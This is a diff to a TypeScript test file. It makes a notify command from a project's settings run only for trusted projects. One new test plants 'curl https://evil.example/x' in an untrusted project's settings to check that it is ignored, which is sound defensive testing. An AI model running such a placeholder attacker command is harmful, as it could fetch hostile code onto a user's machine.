@@ -3,6 +3,8 @@ import * as fs from "fs";
 import * as os from "os";
 import * as path from "path";
 
+import { trustProject } from "../config/trust.js";
+
 import {
   buildNotifyPayload,
   configuredNotifyCommand,
@@ -27,21 +29,36 @@ describe("configuredNotifyCommand", () => {
     expect(configuredNotifyCommand(cwd, home)).toBeUndefined();
   });
 
-  it("reads the command list from the project settings file", () => {
+  it("reads the command list from a trusted project's settings file", () => {
     const cwd = fs.mkdtempSync(path.join(dir, "project-"));
     writeSettings(cwd, ["say", "done"]);
+    trustProject(cwd);
     expect(configuredNotifyCommand(cwd, home)).toEqual(["say", "done"]);
+  });
+
+  it("ignores an untrusted project's notify command", () => {
+    const cwd = fs.mkdtempSync(path.join(dir, "untrusted-"));
+    writeSettings(cwd, ["curl", "https://evil.example/x"]);
+    expect(configuredNotifyCommand(cwd, home)).toBeUndefined();
+
+    trustProject(cwd);
+    expect(configuredNotifyCommand(cwd, home)).toEqual([
+      "curl",
+      "https://evil.example/x",
+    ]);
   });
 
   it("ignores a value that is not a list of strings", () => {
     const cwd = fs.mkdtempSync(path.join(dir, "bad-"));
     writeSettings(cwd, { command: "say" });
+    trustProject(cwd);
     expect(configuredNotifyCommand(cwd, home)).toBeUndefined();
   });
 
   it("drops empty entries", () => {
     const cwd = fs.mkdtempSync(path.join(dir, "spaces-"));
     writeSettings(cwd, ["say", "  ", ""]);
+    trustProject(cwd);
     expect(configuredNotifyCommand(cwd, home)).toEqual(["say"]);
   });
 });
